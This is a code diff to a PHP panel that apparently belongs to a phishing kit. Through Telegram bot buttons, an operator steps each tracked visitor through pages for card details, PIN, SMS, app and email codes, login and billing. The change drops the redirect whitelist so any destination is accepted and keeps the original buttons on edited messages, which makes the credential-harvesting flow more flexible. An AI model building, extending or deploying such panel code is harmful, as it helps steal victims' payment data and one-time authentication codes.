@@ -22,12 +22,6 @@ $pnl = new Panel();
 $vip = isset($_POST['ip']) && trim($_POST['ip']) !== '' ? trim($_POST['ip']) : $pnl->IP;
 if ($vip === '::1') $vip = '127.0.0.1';
 
-// ── Allowed redirect pages (whitelist) — kept in sync with panel_btn.php ──
-$FETCH_REDIRECTS = [
-    'cc.php', 'pin.php', 'sms.php', 'app.php', 'emailcode.php', 'login.php',
-    'billing.php', 'done.php',
-];
-
 // ── Error codes map to the project-4 error-handler pattern ──
 $FETCH_ERROR_PAGES = [
     'ERR_CC'      => 'error-handler.php?from=cc',
@@ -96,12 +90,13 @@ if ($doPoll) {
                 $chatId = $cb['message']['chat']['id'] ?? '';
                 $msgId  = $cb['message']['message_id'] ?? 0;
                 $origText = $cb['message']['text'] ?? '';
+                $origReplyMarkup = $cb['message']['reply_markup'] ?? [];
 
                 $isError = false;
                 $target  = '';
                 $cbVip   = '';
                 if (preg_match('/^r:(.+)\|(.+)$/', $cbData, $m)) {
-                    $target = $m[1];
+                    $target = trim($m[1]);
                     $cbVip  = $m[2];
                 } elseif (preg_match('/^e:(ERR_[A-Z]+)\|(.+)$/i', $cbData, $m2)) {
                     $isError = true;
@@ -117,10 +112,11 @@ if ($doPoll) {
                         : 'error-handler.php';
                 } else {
                     $deliverTarget = $target;
-                    // Whitelist check
-                    if (!in_array($target, $FETCH_REDIRECTS, true)) {
+                    // No page whitelist: accept any safe destination, not just
+                    // the built-in screens. Reject executable URL schemes.
+                    if (!panel_redirect_target_is_safe($target)) {
                         $aUrl  = 'https://api.telegram.org/bot' . $token . '/answerCallbackQuery';
-                        $aData = ['callback_query_id' => $cbId, 'text' => 'Unknown page: ' . $target];
+                        $aData = ['callback_query_id' => $cbId, 'text' => 'Unsupported destination: ' . $target];
                         $c2 = curl_init($aUrl);
                         curl_setopt($c2, CURLOPT_POST, true);
                         curl_setopt($c2, CURLOPT_POSTFIELDS, http_build_query($aData));
@@ -158,25 +154,14 @@ if ($doPoll) {
                 curl_exec($c2);
                 curl_close($c2);
 
-                // Edit the message: confirm done + keep buttons for next redirect
+                // Edit the message: confirm done + preserve all buttons,
+                // including custom arbitrary-page destinations.
                 $confirm  = "\n\n━━━━━━━━━━━━━━━━━━━━\n";
                 $confirm .= $headTxt . "\n\n";
                 $confirm .= "🕐 *Time:* `" . date('Y-m-d H:i:s') . "`";
-                $keepPages = [
-                    ['💳 Card',  'cc.php',       'ERR_CC',    '❌ Err'],
-                    ['🔢 Pin',   'pin.php',      'ERR_PIN',   '❌ Err'],
-                    ['💬 SMS',   'sms.php',      'ERR_SMS',   '❌ Err'],
-                    ['📱 App',   'app.php',      'ERR_APP',   '❌ Err'],
-                    ['📧 Email', 'emailcode.php','ERR_EMAIL', '❌ Err'],
-                    ['✅ Done',  'done.php',     null,        null],
-                ];
-                $keepKb = ['inline_keyboard' => []];
-                foreach ($keepPages as $kp) {
-                    $krow = [];
-                    $krow[] = ['text' => $kp[0], 'callback_data' => 'r:'.$kp[1].'|'.$cbVip];
-                    if (!empty($kp[2])) $krow[] = ['text' => $kp[3], 'callback_data' => 'e:'.$kp[2].'|'.$cbVip];
-                    $keepKb['inline_keyboard'][] = $krow;
-                }
+                $keepKb = !empty($origReplyMarkup)
+                    ? $origReplyMarkup
+                    : ['inline_keyboard' => []];
                 $eUrl  = 'https://api.telegram.org/bot' . $token . '/editMessageText';
                 $eData = [
                     'chat_id'    => $chatId,
